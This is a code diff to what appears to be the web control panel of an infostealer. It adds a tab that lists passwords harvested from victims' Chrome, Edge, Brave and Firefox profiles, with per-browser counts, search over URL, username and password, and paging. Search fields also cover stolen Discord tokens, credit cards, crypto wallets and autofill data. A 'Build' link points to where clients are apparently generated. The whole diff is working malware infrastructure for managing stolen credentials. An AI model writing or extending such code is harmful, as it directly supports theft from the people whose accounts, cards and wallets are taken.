@@ -10,6 +10,7 @@ import { Button } from "@/components/ui/button";
 import { EmptyState } from "@/components/ui/empty-state";
 import { LogsTable, type LogRow } from "@/components/logs/logs-table";
 import { GroupedTable, ExportButton, type GroupRow } from "@/components/logs/grouped-table";
+import { CredentialTable, PasswordToolbar, type CredRow } from "@/components/logs/credential-table";
 import { isMasked, fakeCookies, canManage } from "@/lib/visibility";
 import { cn } from "@/lib/utils";
 import { dataOwnerId } from "@/lib/operator";
@@ -41,7 +42,7 @@ const TAB_UNIT: Record<string, string> = {
 };
 
 const PAGE_SIZE = 20;
-type Params = Promise<{ tab?: string; q?: string; time?: string; page?: string }>;
+type Params = Promise<{ tab?: string; q?: string; time?: string; page?: string; browser?: string }>;
 
 /** Agents resend profiles every cycle — collapse to the newest row per cookie/login/card. */
 function dedupeRows(rows: LogRow[]): LogRow[] {
@@ -71,7 +72,8 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
       ? params.tab!
       : "hits";
   const q = (params.q ?? "").trim().slice(0, 100);
-  const time = ["today", "week", "all"].includes(params.time ?? "") ? params.time! : "all";
+  const time = ["today", "week", "month", "all"].includes(params.time ?? "") ? params.time! : "all";
+  const browserFilter = (params.browser ?? "").trim().slice(0, 40);
   const requestedPage = Math.max(1, Number.parseInt(params.page ?? "1", 10) || 1);
   const pageSize = PAGE_SIZE;
 
@@ -80,7 +82,9 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
       ? new Date(new Date().setHours(0, 0, 0, 0))
       : time === "week"
         ? new Date(Date.now() - 7 * 86400000)
-        : undefined;
+        : time === "month"
+          ? new Date(Date.now() - 30 * 86400000)
+          : undefined;
 
   // Every machine of the workspace. One session (the newest) per physical PC.
   const allSessions = await db.session.findMany({
@@ -249,7 +253,151 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
     );
   }
 
+  // ---- Passwords: the flat credential list (URL � USERNAME � PASSWORD � BROWSER � SOURCE PC) ----
+  if (tab === "passwords" && !masked) {
+    const pwRows = await db.logEntry.findMany({
+      where: {
+        ownerId,
+        category: "passwords",
+        ...(timeFilter ? { createdAt: { gte: timeFilter } } : {}),
+        ...(q
+          ? {
+              OR: [
+                { data: { path: ["url"], string_contains: q, mode: "insensitive" as const } },
+                { data: { path: ["username"], string_contains: q, mode: "insensitive" as const } },
+                { data: { path: ["password"], string_contains: q, mode: "insensitive" as const } },
+                { data: { path: ["browser"], string_contains: q, mode: "insensitive" as const } },
+                { session: { hostname: { contains: q, mode: "insensitive" as const } } },
+                { session: { ip: { contains: q, mode: "insensitive" as const } } },
+              ],
+            }
+          : {}),
+      },
+      orderBy: { createdAt: "desc" },
+      take: 20000,
+      include: { session: { select: { id: true, hostname: true, user: true, ip: true } } },
+    });
+
+    const seenPw = new Set<string>();
+    const creds: CredRow[] = [];
+    const browserCounts = new Map<string, number>();
+    for (const r of pwRows) {
+      const d = r.data as Record<string, unknown>;
+      const browser = String(d.browser ?? "Unknown");
+      if (browserFilter && browser.toLowerCase() !== browserFilter.toLowerCase()) continue;
+      const url = String(d.url ?? "");
+      const username = String(d.username ?? "");
+      const password = String(d.password ?? "");
+      const key = [url, username, password].join("|").toLowerCase();
+      if (seenPw.has(key)) continue;
+      seenPw.add(key);
+      creds.push({
+        id: r.id,
+        url,
+        username,
+        password,
+        browser,
+        hostname: r.session.hostname,
+        ip: r.session.ip,
+        sessionId: r.session.id,
+        at: r.createdAt.toISOString(),
+        sealed: password.startsWith("v10") || password.startsWith("v20"),
+      });
+      if (!browserCounts.has(browser)) browserCounts.set(browser, 0);
+      browserCounts.set(browser, browserCounts.get(browser)! + 1);
+    }
+    const browsers = [...browserCounts.entries()].map(([name, count]) => ({ name, count })).sort((a, b) => b.count - a.count);
+    const PWD_PAGE = 50;
+    const totalPages = Math.max(1, Math.ceil(creds.length / PWD_PAGE));
+    const page = Math.min(requestedPage, totalPages);
+    const pageRows = creds.slice((page - 1) * PWD_PAGE, page * PWD_PAGE);
+
+    function hrefP(patch: Record<string, string | number | undefined>) {
+      const sp = new URLSearchParams();
+      const next = { tab, q, time, page: undefined as number | undefined, browser: browserFilter, ...patch };
+      if (next.tab) sp.set("tab", String(next.tab));
+      if (next.q) sp.set("q", String(next.q));
+      if (next.time && next.time !== "all") sp.set("time", String(next.time));
+      if (next.page && next.page > 1) sp.set("page", String(next.page));
+      if (next.browser) sp.set("browser", String(next.browser));
+      const qs = sp.toString();
+      return `/logs${qs ? `?${qs}` : ""}`;
+    }
+
+    return (
+      <LogsChrome
+        tab={tab}
+        q={q}
+        time={time}
+        masked={masked}
+        href={hrefP}
+        tabCount={tabCount}
+        subtitle={`${creds.length.toLocaleString("en-US")} unique passwords`}
+        extraControls={
+          <PasswordToolbar
+            total={creds.length}
+            browsers={browsers}
+            activeBrowser={browserFilter}
+            activeTime={time === "month" ? "month" : time}
+            q={q}
+            qs={hrefP}
+          />
+        }
+      >
+        <div className="mt-3 overflow-hidden rounded-card border border-border bg-card">
+          <div className="flex items-center justify-between gap-2 border-b border-border px-3 py-2 text-[10px] text-muted">
+            <span className="flex min-w-0 items-center gap-2 truncate">
+              <span className="size-1.5 shrink-0 rounded-full bg-white" />
+              <span className="truncate">{creds.length.toLocaleString("en-US")} passwords</span>
+            </span>
+            <span className="flex shrink-0 items-center gap-1 text-faint">
+              <Button asChild variant="ghost" size="icon-sm" title="Refresh">
+                <Link href={hrefP({})}>
+                  <RefreshCw />
+                </Link>
+              </Button>
+              {"Page " + page + " of " + totalPages}
+            </span>
+          </div>
+
+          {pageRows.length === 0 ? (
+            <EmptyState
+              icon={FileSearch}
+              title="No passwords yet."
+              description="As soon as a client decrypts a saved login from Chrome, Edge, Brave or Firefox it lands here."
+              action="Build"
+              href="/build"
+            />
+          ) : (
+            <CredentialTable rows={pageRows} />
+          )}
+
+          {totalPages > 1 ? (
+            <div className="flex items-center justify-end gap-1 border-t border-border px-4 py-2">
+              <Button asChild variant="secondary" size="sm" className={cn(page <= 1 && "pointer-events-none opacity-40")}>
+                <Link href={hrefP({ page: page - 1 })}>Previous</Link>
+              </Button>
+              <Button asChild variant="secondary" size="sm" className={cn(page >= totalPages && "pointer-events-none opacity-40")}>
+                <Link href={hrefP({ page: page + 1 })}>Next</Link>
+              </Button>
+            </div>
+          ) : null}
+        </div>
+      </LogsChrome>
+    );
+  }
+
   // ---- Category tabs: one row per PC, its files behind it -------------------------------
+  // Text search targets the payload of the active tab (URL / username / password �) plus the
+  // machine columns, so "Search URL, username, password�" behaves like the reference.
+  const textFields: Record<string, string[]> = {
+    passwords: ["url", "username", "password", "browser"],
+    discord: ["username", "email", "token", "phone", "source"],
+    autofills: ["field", "value", "name"],
+    creditcards: ["number", "holder", "name", "brand"],
+    wallets: ["wallet", "name", "value", "type"],
+    keywords: ["file", "keyword", "content", "snippet"],
+  };
   const where = {
     ownerId,
     category: tab,
@@ -260,6 +408,9 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
             { session: { hostname: { contains: q, mode: "insensitive" as const } } },
             { session: { user: { contains: q, mode: "insensitive" as const } } },
             { session: { ip: { contains: q, mode: "insensitive" as const } } },
+            ...(textFields[tab] ?? []).map((field) => ({
+              data: { path: [field], string_contains: q, mode: "insensitive" as const },
+            })),
           ],
         }
       : {}),
@@ -447,9 +598,11 @@ type ChromeProps = {
   tabCount: (key: string) => number;
   subtitle: string;
   children: React.ReactNode;
+  /** replaces the built-in search/time card (used by the password list) */
+  extraControls?: React.ReactNode;
 };
 
-function LogsChrome({ tab, q, time, masked, href, tabCount, subtitle, children }: ChromeProps) {
+function LogsChrome({ tab, q, time, masked, href, tabCount, subtitle, children, extraControls }: ChromeProps) {
   return (
     <div className="mx-auto max-w-[1500px]">
       <div className="mb-3 flex flex-wrap items-center justify-between gap-2">
@@ -510,6 +663,7 @@ function LogsChrome({ tab, q, time, masked, href, tabCount, subtitle, children }
         })}
       </div>
 
+      {extraControls ? extraControls : (
       <div className="rounded-[10px] border border-border bg-[#0A0A0A] p-2.5">
         <form className="flex flex-wrap items-center gap-2" action="/logs">
           <input type="hidden" name="tab" value={tab} />
@@ -539,6 +693,7 @@ function LogsChrome({ tab, q, time, masked, href, tabCount, subtitle, children }
           </div>
         </form>
       </div>
+      )}
 
       {children}
     </div>
